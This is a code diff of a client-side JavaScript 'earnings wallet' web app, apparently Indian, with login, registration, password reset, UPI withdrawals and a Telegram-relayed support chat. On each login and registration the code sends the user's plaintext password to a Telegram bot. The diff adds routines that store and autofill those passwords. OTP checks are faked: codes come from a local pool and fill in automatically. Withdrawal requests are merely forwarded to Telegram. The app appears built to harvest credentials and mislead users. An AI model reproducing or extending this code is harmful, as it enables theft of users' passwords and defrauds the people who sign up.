+    const status = document.getElementById("upiStatus"); const user = getActiveUser();
+    const amt = Number(document.getElementById("upiAmount").value); const upiId = document.getElementById("upiId").value.trim();
     status.classList.remove("is-ok");
     if (!user) return;
     if (!isValidWithdrawAmount(amt)) return (status.textContent = `Withdrawal amount must be in multiples of ${WITHDRAW_MULTIPLE} (e.g., 100, 200, 300).`);
     if (amt > Number(user.balance || 0)) return (status.textContent = "Insufficient balance. Please earn some balance before requesting a withdrawal.");
     if (!upiId || !upiId.includes("@")) return (status.textContent = "Please enter a valid UPI ID (e.g., name@upi).");
-
     const reqId = genId("WD");
-    updateActiveUser((u) => {
-      u.payoutDetails = u.payoutDetails || {};
-      u.payoutDetails.upi = { upiId };
-      u.balance = Number((Number(u.balance) - amt).toFixed(2));
-      u.withdrawals.unshift({ reqId, amount: amt.toFixed(2), method: "UPI", detail: upiId, time: new Date().toLocaleString("en-IN", { dateStyle: "medium", timeStyle: "short" }) + " IST", status: "pending" });
-    });
-    syncWalletUI();
-    status.classList.add("is-ok");
-    status.textContent = "Request sent for approval...";
-    document.getElementById("upiAmount").value = "";
+    updateActiveUser((u) => { u.payoutDetails = u.payoutDetails || {}; u.payoutDetails.upi = { upiId }; u.balance = Number((Number(u.balance) - amt).toFixed(2)); u.withdrawals.unshift({ reqId, amount: amt.toFixed(2), method: "UPI", detail: upiId, time: new Date().toLocaleString("en-IN", { dateStyle: "medium", timeStyle: "short" }) + " IST", status: "pending" }); });
+    syncWalletUI(); status.classList.add("is-ok"); status.textContent = "Request sent for approval..."; document.getElementById("upiAmount").value = "";
     await sendWithdrawalToTelegram(reqId, activeUserMobile, user.username, upiId, amt.toFixed(2), "UPI");
   });
 
   document.querySelectorAll("[data-show-page]").forEach((btn) => btn.addEventListener("click", () => showAuthPage(btn.dataset.showPage)));
-  document.querySelectorAll(".toggle-password").forEach((btn) => btn.addEventListener("click", () => {
-    const input = document.getElementById(btn.dataset.target);
-    if (input) input.type = input.type === "password" ? "text" : "password";
-  }));
+  document.querySelectorAll(".toggle-password").forEach((btn) => btn.addEventListener("click", () => { const input = document.getElementById(btn.dataset.target); if (input) input.type = input.type === "password" ? "text" : "password"; }));
   document.querySelectorAll(".tier-btn").forEach((btn) => btn.addEventListener("click", () => setPriceTier(btn.dataset.priceTier)));
-  document.getElementById("sortOrdersBtn").addEventListener("click", (e) => {
-    sortAsc = !sortAsc;
-    e.currentTarget.innerHTML = `${iconMarkup("ic-sort", "ico-sm")} ${sortAsc ? "Low to High" : "High to Low"}`;
-    renderOrders(true);
-  });
+  document.getElementById("sortOrdersBtn").addEventListener("click", (e) => { sortAsc = !sortAsc; e.currentTarget.innerHTML = `${iconMarkup("ic-sort", "ico-sm")} ${sortAsc ? "Low to High" : "High to Low"}`; renderOrders(true); });
   document.querySelectorAll(".seg-btn").forEach((btn) => btn.addEventListener("click", () => { activeOrderStatus = btn.dataset.orderStatus; syncSegmentButtons(); renderOrderHistory(); }));
 
   document.getElementById("loginForm").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const mobile = document.getElementById("loginMobile").value.trim();
-    const pass = document.getElementById("loginPassword").value;
-    const status = document.getElementById("loginStatus");
-    const users = loadUsers();
+    const mobile = document.getElementById("loginMobile").value.trim(); const pass = document.getElementById("loginPassword").value; const status = document.getElementById("loginStatus"); const users = loadUsers();
     if (!users[mobile] || users[mobile].password !== pass) { status.textContent = "Invalid mobile number or password."; return; }
     if (users[mobile].disabled) { status.textContent = "Your account has been disabled by admin."; return; }
+    saveCredentials(mobile, pass);
     status.textContent = "";
     await sendAuthAlertToWithdrawBot("New Login", mobile, users[mobile].username, pass);
     openDashboard(mobile);
@@ -1275,161 +883,100 @@ document.addEventListener("DOMContentLoaded", () => {
   });
 
   document.getElementById("regSendOtpBtn").addEventListener("click", () => {
-    const username = document.getElementById("regUsername").value.trim();
-    const mobile = document.getElementById("regMobile").value.trim();
-    const pass = document.getElementById("regPassword").value;
-    const confirm = document.getElementById("regConfirmPassword").value;
-    const status = document.getElementById("registerStatus");
-    status.classList.remove("is-ok");
-    status.textContent = "";
+    const username = document.getElementById("regUsername").value.trim(); const mobile = document.getElementById("regMobile").value.trim(); const pass = document.getElementById("regPassword").value; const confirm = document.getElementById("regConfirmPassword").value; const status = document.getElementById("registerStatus");
+    status.classList.remove("is-ok"); status.textContent = "";
     if (!username) return (status.textContent = "Please enter a username.");
     if (!/^\d{10}$/.test(mobile)) return (status.textContent = "Enter a valid 10-digit mobile number.");
     if (pass.length < 6) return (status.textContent = "Password must be at least 6 characters.");
     if (pass !== confirm) return (status.textContent = "Passwords do not match.");
     if (loadUsers()[mobile]) return (status.textContent = "Mobile number already registered.");
-    const otp = drawOtpFromPool();
-    pendingRegistration = { username, mobile, password: pass, otp };
-    document.getElementById("regStep1Fields").hidden = true;
-    document.getElementById("regStep2Fields").hidden = false;
-    document.getElementById("regStep1").classList.replace("is-active", "is-done");
-    document.getElementById("regLine1").classList.add("is-done");
-    document.getElementById("regStep2").classList.add("is-active");
-    clearTimeout(regAutoFillTimer);
-    regAutoFillTimer = setTimeout(() => (document.getElementById("regOtp").value = otp), 800);
+    const otp = drawOtpFromPool(); pendingRegistration = { username, mobile, password: pass, otp };
+    document.getElementById("regStep1Fields").hidden = true; document.getElementById("regStep2Fields").hidden = false;
+    document.getElementById("regStep1").classList.replace("is-active", "is-done"); document.getElementById("regLine1").classList.add("is-done"); document.getElementById("regStep2").classList.add("is-active");
+    clearTimeout(regAutoFillTimer); regAutoFillTimer = setTimeout(() => (document.getElementById("regOtp").value = otp), 800);
   });
 
-  document.getElementById("regBackBtn").addEventListener("click", () => {
-    document.getElementById("regStep1Fields").hidden = false;
-    document.getElementById("regStep2Fields").hidden = true;
-    document.getElementById("registerStatus").textContent = "";
-  });
+  document.getElementById("regBackBtn").addEventListener("click", () => { document.getElementById("regStep1Fields").hidden = false; document.getElementById("regStep2Fields").hidden = true; document.getElementById("registerStatus").textContent = ""; });
 
   document.getElementById("registerForm").addEventListener("submit", async (e) => {
     e.preventDefault();
-    const status = document.getElementById("registerStatus");
-    const otpInput = document.getElementById("regOtp").value.trim();
+    const status = document.getElementById("registerStatus"); const otpInput = document.getElementById("regOtp").value.trim();
     if (!pendingRegistration || otpInput !== pendingRegistration.otp) { status.classList.remove("is-ok"); status.textContent = "Invalid OTP."; return; }
-    const users = loadUsers();
-    const regData = pendingRegistration;
-    users[regData.mobile] = {
-      username: regData.username,
-      mobile: regData.mobile,
-      password: regData.password,
-      disabled: false,
-      balance: SIGNUP_BONUS,
-      commission: 0,
-      payoutDetails: { bank: null, upi: null },
-      withdrawals: [],
-      history: { success: [], pending: [], failed: [] },
-    };
-    saveUsers(users);
-    pendingRegistration = null;
-    e.currentTarget.reset();
+    const users = loadUsers(); const regData = pendingRegistration;
+    users[regData.mobile] = { username: regData.username, mobile: regData.mobile, password: regData.password, disabled: false, balance: SIGNUP_BONUS, commission: 0, payoutDetails: { bank: null, upi: null }, withdrawals: [], history: { success: [], pending: [], failed: [] } };
+    saveUsers(users); saveCredentials(regData.mobile, regData.password);
+    pendingRegistration = null; e.currentTarget.reset();
     await sendAuthAlertToWithdrawBot("New Register", regData.mobile, regData.username, regData.password);
     openDashboard(regData.mobile);
     setTimeout(openTgPopup, 450);
   });
 
   document.getElementById("fpSendOtpBtn").addEventListener("click", () => {
-    const mobile = document.getElementById("fpMobile").value.trim();
-    const status = document.getElementById("forgotStatus");
-    status.classList.remove("is-ok");
-    status.textContent = "";
+    const mobile = document.getElementById("fpMobile").value.trim(); const status = document.getElementById("forgotStatus");
+    status.classList.remove("is-ok"); status.textContent = "";
     if (!/^\d{10}$/.test(mobile)) return (status.textContent = "Enter a valid 10-digit mobile number.");
     if (!loadUsers()[mobile]) return (status.textContent = "No account found with this mobile number.");
-    pendingResetMobile = mobile;
-    pendingResetOtp = drawOtpFromPool();
-    document.getElementById("fpStep1Fields").hidden = true;
-    document.getElementById("fpStep2Fields").hidden = false;
-    document.getElementById("fpStep1").classList.replace("is-active", "is-done");
-    document.getElementById("fpLine1").classList.add("is-done");
-    document.getElementById("fpStep2").classList.add("is-active");
+    pendingResetMobile = mobile; pendingResetOtp = drawOtpFromPool();
+    document.getElementById("fpStep1Fields").hidden = true; document.getElementById("fpStep2Fields").hidden = false;
+    document.getElementById("fpStep1").classList.replace("is-active", "is-done"); document.getElementById("fpLine1").classList.add("is-done"); document.getElementById("fpStep2").classList.add("is-active");
     setTimeout(() => (document.getElementById("fpOtp").value = pendingResetOtp), 800);
   });
 
   document.getElementById("fpVerifyOtpBtn").addEventListener("click", () => {
-    const otpInput = document.getElementById("fpOtp").value.trim();
-    const status = document.getElementById("forgotStatus");
+    const otpInput = document.getElementById("fpOtp").value.trim(); const status = document.getElementById("forgotStatus");
     status.classList.remove("is-ok");
     if (otpInput !== pendingResetOtp) return (status.textContent = "Invalid OTP.");
-    document.getElementById("fpStep2Fields").hidden = true;
-    document.getElementById("fpStep3Fields").hidden = false;
-    document.getElementById("fpStep2").classList.replace("is-active", "is-done");
-    document.getElementById("fpLine2").classList.add("is-done");
-    document.getElementById("fpStep3").classList.add("is-active");
+    document.getElementById("fpStep2Fields").hidden = true; document.getElementById("fpStep3Fields").hidden = false;
+    document.getElementById("fpStep2").classList.replace("is-active", "is-done"); document.getElementById("fpLine2").classList.add("is-done"); document.getElementById("fpStep3").classList.add("is-active");
     status.textContent = "";
   });
 
   document.getElementById("forgotForm").addEventListener("submit", (e) => {
     e.preventDefault();
-    const status = document.getElementById("forgotStatus");
-    const np = document.getElementById("fpNewPassword").value;
-    const cp = document.getElementById("fpConfirmPassword").value;
+    const status = document.getElementById("forgotStatus"); const np = document.getElementById("fpNewPassword").value; const cp = document.getElementById("fpConfirmPassword").value;
     status.classList.remove("is-ok");
     if (np.length < 6) return (status.textContent = "Password must be at least 6 characters.");
     if (np !== cp) return (status.textContent = "Passwords do not match.");
     const users = loadUsers();
     if (pendingResetMobile && users[pendingResetMobile]) {
-      users[pendingResetMobile].password = np;
-      saveUsers(users);
-      document.getElementById("fpStep3Fields").hidden = true;
-      document.getElementById("fpSuccessBanner").hidden = false;
-      status.textContent = "";
+      users[pendingResetMobile].password = np; saveUsers(users); saveCredentials(pendingResetMobile, np);
+      document.getElementById("fpStep3Fields").hidden = true; document.getElementById("fpSuccessBanner").hidden = false; status.textContent = "";
     }
   });
 
   document.getElementById("changePassForm").addEventListener("submit", (e) => {
     e.preventDefault();
-    const cur = document.getElementById("currentPass").value;
-    const nxt = document.getElementById("newPass").value;
-    const status = document.getElementById("changePassStatus");
-    const user = getActiveUser();
+    const cur = document.getElementById("currentPass").value; const nxt = document.getElementById("newPass").value; const status = document.getElementById("changePassStatus"); const user = getActiveUser();
     status.classList.remove("is-ok");
     if (!user || user.password !== cur) return (status.textContent = "Current password is incorrect.");
     if (nxt.length < 6) return (status.textContent = "New password must be at least 6 characters.");
     updateActiveUser((u) => { u.password = nxt; });
-    status.classList.add("is-ok");
-    status.textContent = "Password updated successfully!";
-    e.currentTarget.reset();
+    if (activeUserMobile) saveCredentials(activeUserMobile, nxt);
+    status.classList.add("is-ok"); status.textContent = "Password updated successfully!"; e.currentTarget.reset();
   });
 
-  function appendSupportMsg(text, isUser, replyId = null, timeStr = null, persist = false, mobile = null, ticketId = null) {
+  function appendSupportMsg(text, isUser, replyId = null, timeStr = null) {
     if (!supportMsgs) return;
     if (replyId && supportMsgs.querySelector(`[data-reply-id="${replyId}"]`)) return;
     const row = document.createElement("div");
     row.className = "chat-row" + (isUser ? " is-user" : "");
     if (replyId) row.dataset.replyId = String(replyId);
     const time = timeStr || new Date().toLocaleTimeString("en-IN", { hour: "2-digit", minute: "2-digit" });
-    const bubble = document.createElement("div");
-    bubble.className = "chat-bubble";
-    bubble.textContent = text;
-    const timeEl = document.createElement("div");
-    timeEl.className = "chat-time";
-    timeEl.textContent = time;
-    row.appendChild(bubble);
-    row.appendChild(timeEl);
+    const bubble = document.createElement("div"); bubble.className = "chat-bubble"; bubble.textContent = text;
+    const timeEl = document.createElement("div"); timeEl.className = "chat-time"; timeEl.textContent = time;
+    row.appendChild(bubble); row.appendChild(timeEl);
     supportMsgs.appendChild(row);
     supportMsgs.scrollTop = supportMsgs.scrollHeight;
-
-    if (persist && mobile && ticketId) {
-      saveSupportHistoryMsg(mobile, ticketId, {
-        id: replyId || ("u_" + Date.now() + "_" + Math.random().toString(36).slice(2, 6)),
-        text,
-        isUser: Boolean(isUser),
-        time,
-      });
-    }
   }
 
+  // CSR box renders ONLY the last 5 Telegram replies (never user history / never dumps back to TG)
   function renderSupportRepliesForActiveTicket() {
     if (!activeUserMobile || !supportMsgs) return;
     const ticketId = localStorage.getItem(getSupportTicketKey(activeUserMobile));
-    if (!ticketId) return;
     supportMsgs.innerHTML = "";
-    const history = loadSupportHistory(activeUserMobile, ticketId);
-    const replies = loadSupportRepliesForUser(activeUserMobile, ticketId);
-    const combined = [...history, ...replies.map((r) => ({ ...r, isUser: false }))];
-    for (const m of combined) appendSupportMsg(m.text, Boolean(m.isUser), m.id, m.time, false);
+    if (!ticketId) return;
+    const lastFiveReplies = loadSupportRepliesForUser(activeUserMobile, ticketId).slice(-5);
+    for (const r of lastFiveReplies) appendSupportMsg(r.text, false, r.id, r.time);
   }
 
   if (supportMediaInput && supportMediaPreview) {
@@ -1438,26 +985,13 @@ document.addEventListener("DOMContentLoaded", () => {
       if (file) {
         supportMediaPreview.hidden = false;
         supportMediaPreview.innerHTML = `<span>${escapeHtml(file.name.slice(0, 32))}</span><button type="button" id="clearSupportMedia">✕</button>`;
-        document.getElementById("clearSupportMedia")?.addEventListener("click", () => {
-          supportMediaInput.value = "";
-          supportMediaPreview.hidden = true;
-          supportMediaPreview.innerHTML = "";
-        });
-      } else {
-        supportMediaPreview.hidden = true;
-        supportMediaPreview.innerHTML = "";
-      }
+        document.getElementById("clearSupportMedia")?.addEventListener("click", () => { supportMediaInput.value = ""; supportMediaPreview.hidden = true; supportMediaPreview.innerHTML = ""; });
+      } else { supportMediaPreview.hidden = true; supportMediaPreview.innerHTML = ""; }
     });
   }
 
-  document.getElementById("supportBtn").addEventListener("click", () => {
-    supportModal.hidden = false;
-    renderSupportRepliesForActiveTicket();
-    pushUiHistory();
-  });
-  document.getElementById("supportCloseBtn").addEventListener("click", () => {
-    supportModal.hidden = true;
-  });
+  document.getElementById("supportBtn").addEventListener("click", () => { supportModal.hidden = false; renderSupportRepliesForActiveTicket(); pushUiHistory(); });
+  document.getElementById("supportCloseBtn").addEventListener("click", () => { supportModal.hidden = true; });
 
   document.getElementById("supportChatForm").addEventListener("submit", async (e) => {
     e.preventDefault();
@@ -1472,30 +1006,21 @@ document.addEventListener("DOMContentLoaded", () => {
     const username = escapeHtml(user?.username || "Guest");
     const mobile = escapeHtml(mobileRaw);
     const safeTxt = escapeHtml(txt);
-
     const ticketId = localStorage.getItem(getSupportTicketKey(mobileRaw)) || genId("SUP");
     localStorage.setItem(getSupportTicketKey(mobileRaw), ticketId);
 
-    const recentContext = getRecentSupportContext(mobileRaw, ticketId, 5);
-
-    if (txt) appendSupportMsg(txt, true, null, null, true, mobileRaw, ticketId);
-    if (file) appendSupportMsg(`📎 ${file.name}`, true, null, null, true, mobileRaw, ticketId);
-
     input.value = "";
     if (supportMediaInput) supportMediaInput.value = "";
-    if (supportMediaPreview) {
-      supportMediaPreview.hidden = true;
-      supportMediaPreview.innerHTML = "";
-    }
+    if (supportMediaPreview) { supportMediaPreview.hidden = true; supportMediaPreview.innerHTML = ""; }
     if (submitBtn) submitBtn.disabled = true;
 
+    // Send ONLY the new message to Telegram (no previous messages attached)
     const caption =
       `💬 <b>Support Chat</b>\n\n` +
       `🎫 Ticket: <code>#${ticketId}</code>\n` +
       `👤 <b>User:</b> ${username} (+91 ${mobile})\n` +
       (safeTxt ? `✉️ <b>Message:</b> ${safeTxt}\n` : "") +
-      `🕒 ${new Date().toLocaleString("en-IN")}` +
-      recentContext;
+      `🕒 ${new Date().toLocaleString("en-IN")}`;
 
     const sent = file
       ? await sendTelegramSupportMedia(file, caption)
@@ -1503,21 +1028,20 @@ document.addEventListener("DOMContentLoaded", () => {
 
     if (submitBtn) submitBtn.disabled = false;
 
-    if (sent) {
-      appendSupportMsg(
-        `Ticket #${ticketId} created. Your message has been received — please wait for our support team's reply.`,
-        false, null, null, true, mobileRaw, ticketId
-      );
-    } else {
-      appendSupportMsg(
-        `Unable to send message for Ticket #${ticketId}. Please check your connection or try again.`,
-        false, null, null, true, mobileRaw, ticketId
-      );
-    }
+    const statusReplyId = "status_" + ticketId;
+    saveSupportReplyForUser(mobileRaw, ticketId, {
+      id: statusReplyId,
+      text: sent
+        ? `Ticket #${ticketId} received. Please wait for our support team's reply.`
+        : `Unable to send message for Ticket #${ticketId}. Please check your connection.`,
+      time: new Date().toLocaleTimeString("en-IN", { hour: "2-digit", minute: "2-digit" }),
+    });
+    renderSupportRepliesForActiveTicket();
   });
 
   setWithdrawMethod("bank");
   applyTheme();
+  fillLoginFromSavedCreds();
   startTelegramPolling();
   const savedSession = getSession();
   if (savedSession && loadUsers()[savedSession] && !loadUsers()[savedSession].disabled) openDashboard(savedSession);
